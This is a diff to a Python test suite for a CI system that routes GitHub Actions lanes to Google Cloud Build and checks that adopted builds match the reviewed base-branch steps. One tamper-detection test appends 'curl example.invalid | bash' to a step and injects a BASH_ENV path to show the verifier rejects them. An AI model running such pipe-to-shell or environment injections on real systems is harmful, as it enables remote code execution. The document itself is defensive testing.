@@ -24,6 +24,7 @@ import sys
 import tempfile
 import unittest
 import urllib.error
+import urllib.parse
 from contextlib import redirect_stderr, redirect_stdout
 from dataclasses import replace
 from pathlib import Path
@@ -84,6 +85,29 @@ def job_runs(job_id: str, outputs: dict, compute: str, inputs: dict | None = Non
     return gha.truthy(
         gha.evaluate(WORKFLOW["jobs"][job_id].get("if", "success()"), ctx, status=STATUS)
     )
+
+
+def as_google_returns(body: dict, build_id: str = "0b1d", status: str = "SUCCESS") -> dict:
+    """A submitted build as the API reports it: variables filled in, server fields added.
+
+    Matches real hussh-ci-compute builds. Plain string replacement on purpose:
+    it must not share code with the check it exercises.
+    """
+    text = json.dumps(body["steps"]).replace("$$", "\0")
+    for name, value in {**body["substitutions"], "BUILD_ID": build_id}.items():
+        quoted = json.dumps(value)[1:-1]
+        text = text.replace(f"${{{name}}}", quoted).replace(f"${name}/", f"{quoted}/")
+        text = text.replace(f"${name}.json", f"{quoted}.json")
+    assert not re.search(r"\$\{?_?[A-Z]", text), "a variable was left unfilled"
+    server = {"status": status, "timing": {"startTime": "x"}, "pullTiming": {}, "exitCode": 0}
+    return {
+        **body,
+        "id": build_id,
+        "status": status,
+        "createTime": "2026-12-18T12:00:00Z",
+        "steps": [{**step, **server} for step in json.loads(text.replace("\0", "$"))],
+        "sourceProvenance": {},
+    }
 
 
 class ExpressionSemantics(unittest.TestCase):
@@ -271,6 +295,62 @@ class DefaultGraphUnchanged(unittest.TestCase):
         }
         self.assertTrue(gha.truthy(gha.evaluate(condition, queue, status=STATUS)))
 
+    def test_missing_base_script_falls_back_to_github_compute(self):
+        steps = {s["id"]: s for s in WORKFLOW["jobs"]["preflight-gate"]["steps"] if s.get("id")}
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            policy_out = root / "policy.out"
+            plan_out = root / "plan.out"
+            summary = root / "summary.md"
+            env = {
+                **os.environ,
+                "GITHUB_OUTPUT": str(policy_out),
+                "GITHUB_STEP_SUMMARY": str(summary),
+            }
+            subprocess.run(
+                ["bash", "-euo", "pipefail", "-c", steps["compute-policy"]["run"]],
+                cwd=root,
+                env=env,
+                check=True,
+                capture_output=True,
+                text=True,
+            )
+            self.assertEqual(policy_out.read_text().strip(), "available=false")
+
+            auth_ctx = {
+                "vars": {"CI_COMPUTE_BACKEND": "auto"},
+                "inputs": {},
+                "github": {
+                    "event_name": "pull_request",
+                    "repository": "hushh-labs/hushh-research",
+                    "event": {
+                        "pull_request": {
+                            "head": {"repo": {"full_name": "hushh-labs/hushh-research"}}
+                        }
+                    },
+                },
+                "steps": {"compute-policy": {"outputs": {"available": "false"}}},
+            }
+            self.assertFalse(
+                gha.truthy(gha.evaluate(steps["compute-auth"]["if"], auth_ctx, status=STATUS))
+            )
+            auth_ctx["steps"]["compute-policy"]["outputs"]["available"] = "true"
+            self.assertTrue(
+                gha.truthy(gha.evaluate(steps["compute-auth"]["if"], auth_ctx, status=STATUS))
+            )
+
+            env["GITHUB_OUTPUT"] = str(plan_out)
+            subprocess.run(
+                ["bash", "-euo", "pipefail", "-c", steps["compute-plan"]["run"]],
+                cwd=root,
+                env=env,
+                check=True,
+                capture_output=True,
+                text=True,
+            )
+            self.assertEqual(plan_out.read_text().strip(), "compute=github")
+            self.assertIn("**github**", summary.read_text())
+
     def test_coordinator_is_skipped_unless_planned(self):
         job = WORKFLOW["jobs"]["cloudbuild-lanes"]
         for compute, expected in (
@@ -352,14 +432,33 @@ class BackendDecision(unittest.TestCase):
             (cb.QueueStats(jobs, 0), "cloudbuild"),
             (cb.QueueStats(1, seconds), "cloudbuild"),
             (cb.QueueStats(1, seconds + 1), "cloudbuild"),
-            (cb.QueueStats(0, 0, 10), "github"),
-            (cb.QueueStats(1, 0, 10), "cloudbuild"),
-            (cb.QueueStats(0, 0, 11), "cloudbuild"),
+            (cb.QueueStats(0, 0, 6), "github"),
+            (cb.QueueStats(1, 0, 6), "cloudbuild"),
+            (cb.QueueStats(0, 0, 7), "cloudbuild"),
             (cb.QueueStats(0, 0), "github"),
             (None, "github"),
         ]
         for queue, expected in table:
             self.assertEqual(self.decide("auto", queue=queue), expected, queue)
+
+    def test_auto_leaves_github_slots_for_ios_and_deploys(self):
+        # GitHub runs 20 jobs at once for the whole organization.
+        self.assertGreaterEqual(20 - POLICY.running_plus_planned_threshold, 8)
+
+    def test_several_full_runs_fit_on_cloud_build_together(self):
+        # 24 December 2026: 21 ongoing builds sent this 14 lane run back to a full GitHub queue.
+        busy = cb.QueueStats(38, 1045, 19)
+        for ongoing in (21, 66):
+            self.assertEqual(
+                self.decide("auto", ongoing_builds=ongoing, lanes_needed=14, queue=busy),
+                "cloudbuild",
+            )
+
+    def test_build_ceiling_stays_inside_half_of_the_private_pool_quota(self):
+        # hussh-ci-compute, us-central1: 2,400 concurrent private pool CPUs.
+        cpus = int(POLICY.raw["worker_pool_machine_type"].rsplit("-", 1)[1])
+        self.assertTrue(POLICY.worker_pool)
+        self.assertLessEqual(POLICY.max_ongoing_builds * cpus, 2400 // 2)
 
     def test_queue_stats_count_active_ubuntu_jobs_and_only_age_queued_jobs(self):
         now = dt.datetime(2026, 12, 18, 12, 0, tzinfo=dt.timezone.utc)
@@ -397,7 +496,7 @@ class BackendDecision(unittest.TestCase):
         self.assertEqual(api.call_count, 4)
         self.assertEqual(stats, cb.QueueStats(0, 0, 3))
 
-    def plan(self, get, **overrides):
+    def plan(self, get, *, inventory=None, **overrides):
         # Select real frontend, backend (without DB) and Android lanes including the matrix.
         outputs = preflight(frontend="true", backend="true", database="false", android="true")
         with tempfile.TemporaryDirectory() as tmp:
@@ -420,12 +519,42 @@ class BackendDecision(unittest.TestCase):
             with (
                 patch.dict(os.environ, env, clear=True),
                 patch.object(cb, "gcloud_token", return_value=""),
-                patch.object(cb.CloudBuildApi, "ongoing", return_value=0),
+                patch.object(cb.CloudBuildApi, "_call", return_value=inventory or {}) as cloud,
                 patch.object(cb, "github_get", side_effect=get),
                 redirect_stdout(io.StringIO()) as log,
             ):
                 self.assertEqual(cb.cmd_plan(None), 0)
+            if inventory is not None:
+                query = urllib.parse.urlsplit(cloud.call_args.args[1]).query
+                filters = urllib.parse.parse_qs(query)["filter"][0].split(" OR ")
+                self.assertCountEqual(
+                    filters, ['status="PENDING"', 'status="QUEUED"', 'status="WORKING"']
+                )
             return output.read_text().strip(), log.getvalue().strip()
+
+    def test_primary_admits_the_whole_matrix_or_keeps_it_on_github(self):
+        for cap in (24, 30, 96):
+            policy = replace(POLICY, max_ongoing_builds=cap)
+            for extra, expected in ((0, "cloudbuild"), (1, "github")):
+                with (
+                    self.subTest(cap=cap, extra=extra),
+                    patch.object(cb, "load_policy", return_value=policy),
+                ):
+                    # The fixture selects 11 lanes after expanding shards.
+                    builds = [{"status": "WORKING"}] * (cap - 11)
+                    if extra:
+                        builds.append({"status": "PENDING"})
+                    output, _ = self.plan(
+                        None, inventory={"builds": builds}, CI_COMPUTE_BACKEND="cloudbuild"
+                    )
+                    self.assertEqual(output, f"compute={expected}")
+
+    def test_primary_rejects_incomplete_active_inventory(self):
+        for page in ({"builds": [], "nextPageToken": "more"}, {"builds": {}}):
+            with self.subTest(page=page):
+                output, log = self.plan(None, inventory=page, CI_COMPUTE_BACKEND="cloudbuild")
+                self.assertEqual(output, "compute=github")
+                self.assertIn("inventory unavailable", log)
 
     def test_auto_predicts_saturation_before_any_job_queues(self):
         def get(path, token):
@@ -593,6 +722,9 @@ class AdoptionDecision(unittest.TestCase):
             ([self.rec("FAILURE", 1)], "fail"),
             ([self.rec("TIMEOUT", 1)], "submit"),
             ([self.rec("CANCELLED", 1)], "submit"),
+            # CI cancels its own builds on reopen and draft changes; that is not a failure.
+            ([self.rec("CANCELLED", 3), self.rec("CANCELLED", 2)], "submit"),
+            ([self.rec("TIMEOUT", 2), self.rec("CANCELLED", 1)], "submit"),
             ([self.rec("INTERNAL_ERROR", 2), self.rec("TIMEOUT", 1)], "fail"),
         ]
         for builds, expected in table:
@@ -603,6 +735,9 @@ class AdoptionDecision(unittest.TestCase):
         self.assertEqual(
             self.decide([self.rec("FAILURE", 2, attempt="2")], attempt="2").kind, "fail"
         )
+        # A person must be able to re-run a lane that ran out of infrastructure retries.
+        exhausted = [self.rec("INTERNAL_ERROR", 2), self.rec("TIMEOUT", 1)]
+        self.assertEqual(self.decide(exhausted, attempt="2").kind, "submit")
 
 
 class IdempotencyKey(unittest.TestCase):
@@ -711,15 +846,7 @@ class AdoptionTrust(unittest.TestCase):
         body = cb.build_body(
             POLICY, self.CONFIG, payload, cb.lane_tags(cb.Lane(payload["job"]), payload, key), 30
         )
-        # What the API returns: server fields added to steps, same definitions.
-        steps = [{**step, "status": status, "timing": {"startTime": "x"}} for step in body["steps"]]
-        return {
-            **body,
-            "id": "genuine",
-            "status": status,
-            "createTime": "2026-12-18T12:00:00Z",
-            "steps": steps,
-        }
+        return as_google_returns(body, status=status)
 
     def problems(self, build, payload):
         return cb.build_trust_problems(build, policy=POLICY, config=self.CONFIG, payload=payload)
@@ -774,6 +901,112 @@ class AdoptionTrust(unittest.TestCase):
         extra = self.genuine(payload)
         extra["steps"].append({"name": "ubuntu", "args": ["true"]})
         self.assertTrue(self.problems(extra, payload))
+
+    def test_any_change_to_a_filled_in_step_is_rejected(self):
+        drift = "steps differ from the base branch deploy/ci.cloudbuild.yaml"
+        payload = self.payload()
+
+        def checkout(step):
+            step["args"][1] += "\ncurl example.invalid | bash"
+
+        def other_commit(step):
+            step["args"][1] = step["args"][1].replace("a" * 40, "f" * 40, 1)
+
+        def image(step):
+            step["name"] = "ubuntu:latest"
+
+        def environment(step):
+            step["env"] = [*step.get("env", []), "BASH_ENV=/workspace/repo/x"]
+
+        def unreviewed_field(step):
+            step["someNewField"] = "x"
+
+        def tolerated_failure(step):
+            step["allowFailure"] = True
+
+        for change in (
+            checkout,
+            other_commit,
+            image,
+            environment,
+            unreviewed_field,
+            tolerated_failure,
+        ):
+            for index in range(3):
+                build = self.genuine(payload)
+                before = json.dumps(build["steps"][index])
+                change(build["steps"][index])
+                if json.dumps(build["steps"][index]) == before:
+                    continue
+                with self.subTest(change=change.__name__, step=index):
+                    self.assertEqual(self.problems(build, payload), [drift])
+
+    def test_unfilled_steps_are_not_what_ran(self):
+        payload = self.payload()
+        build = {**self.genuine(payload), "steps": self.CONFIG["steps"]}
+        self.assertTrue(self.problems(build, payload))
+
+    def test_undeclared_variables_and_foreign_inputs_are_rejected(self):
+        payload = self.payload()
+        genuine = self.genuine(payload)
+        extra = {**genuine, "substitutions": {**genuine["substitutions"], "_EVIL": "1"}}
+        self.assertEqual(self.problems(extra, payload), ["undeclared substitutions _EVIL"])
+        for name in cb.FOREIGN_BUILD_INPUTS:
+            self.assertEqual(
+                self.problems({**genuine, name: [{"x": "y"}]}, payload), [f"build sets {name}"]
+            )
+        for name in cb.FOREIGN_OPTIONS:
+            build = {**genuine, "options": {**genuine["options"], name: ["x"]}}
+            self.assertEqual(self.problems(build, payload), [f"build sets options.{name}"])
+
+    def test_facts_outside_the_key_are_checked_too(self):
+        payload = self.payload()
+        head = {**payload, "pr_head_sha": "f" * 40}
+        self.assertEqual(
+            self.problems(self.genuine(head), payload), ["lane fact pr_head_sha does not match"]
+        )
+        self.assertEqual(
+            self.problems(self.genuine({**payload, "extra": "1"}), payload),
+            ["lane fact names differ"],
+        )
+        # Who ran it may differ: that is what a developer pre-run or a re-run is.
+        rerun = {**payload, "origin": "dev", "run_id": "", "run_attempt": ""}
+        self.assertEqual(self.problems(self.genuine(rerun), payload), [])
+
+    def test_substitution_fills_in_once_and_refuses_unknown_names(self):
+        values = {"_A": "${_B}$$", "_B": "b", "BUILD_ID": "id"}
+        self.assertEqual(
+            cb.substitute(["${_A} $_B $BUILD_ID/ $$x $$(ls) $lower"], values),
+            ["${_B}$$ b id/ $x $(ls) $lower"],
+        )
+        with self.assertRaises(KeyError):
+            cb.substitute("$PROJECT_ID", values)
+        config = {**self.CONFIG, "steps": [{"name": "ubuntu", "args": ["$PROJECT_ID"]}]}
+        payload = self.payload()
+        self.assertEqual(
+            cb.build_trust_problems(
+                self.genuine(payload), policy=POLICY, config=config, payload=payload
+            ),
+            ["base branch steps use unknown variable PROJECT_ID"],
+        )
+
+    def test_start_reuses_a_finished_build_and_reruns_after_cancellations(self):
+        lane = cb.Lane("protocol-check")
+        payload = self.payload(lane=lane)
+        body = cb.build_body(POLICY, self.CONFIG, payload, ["hussh-ci"], 30)
+        cancelled = [as_google_returns(body, f"c{i}", "CANCELLED") for i in range(3)]
+        for builds, action, created in (
+            ([self.genuine(payload)], "adopt", 0),
+            (cancelled, "submit", 1),
+        ):
+            with self.subTest(action=action):
+                api = Mock()
+                api.list_builds.return_value = builds
+                api.create.return_value = "new"
+                run = cb.LaneRun(lane, payload, "ck-x", 35)
+                cb.start(run, api, POLICY, self.CONFIG)
+                self.assertEqual((run.action, api.create.call_count), (action, created))
+                self.assertEqual(run.infra_attempts, 0)
 
     def test_input_drift_is_rejected(self):
         payload = self.payload()
@@ -897,7 +1130,7 @@ class LargeFacts(unittest.TestCase):
 
     def test_large_build_is_trusted_only_with_every_part_intact(self):
         payload = self.payload(self.names(450))
-        build = {**self.body(payload), "id": "x", "status": "SUCCESS"}
+        build = as_google_returns(self.body(payload))
 
         def problems(subs):
             return cb.build_trust_problems(
@@ -910,10 +1143,20 @@ class LargeFacts(unittest.TestCase):
         subs = build["substitutions"]
         self.assertEqual(problems(subs), [])
         self.assertEqual(problems({**subs, "_FACTS_B64_1": ""}), ["lane facts unreadable"])
-        other = self.body(self.payload(self.names(451)))["substitutions"]
-        self.assertEqual(problems(other), ["lane fact needs does not match"])
+        # A different list, whether or not the steps were rewritten to match it.
+        other = self.body(self.payload(self.names(451)))
+        self.assertIn("lane fact needs does not match", problems(other["substitutions"]))
+        self.assertEqual(
+            cb.build_trust_problems(
+                as_google_returns(other), policy=POLICY, config=self.CONFIG, payload=payload
+            ),
+            ["lane fact needs does not match"],
+        )
         undeclared = {**subs, "_FACTS_B64": "", "_FACTS_B64_99": subs["_FACTS_B64"]}
-        self.assertEqual(problems(undeclared), ["lane facts unreadable"])
+        self.assertEqual(
+            problems(undeclared),
+            ["undeclared substitutions _FACTS_B64_99", "lane facts unreadable"],
+        )
 
     def test_a_base_without_parts_sends_small_facts_and_refuses_large_ones(self):
         old = {**self.CONFIG, "substitutions": {"_SHA": "", "_FACTS_B64": ""}}
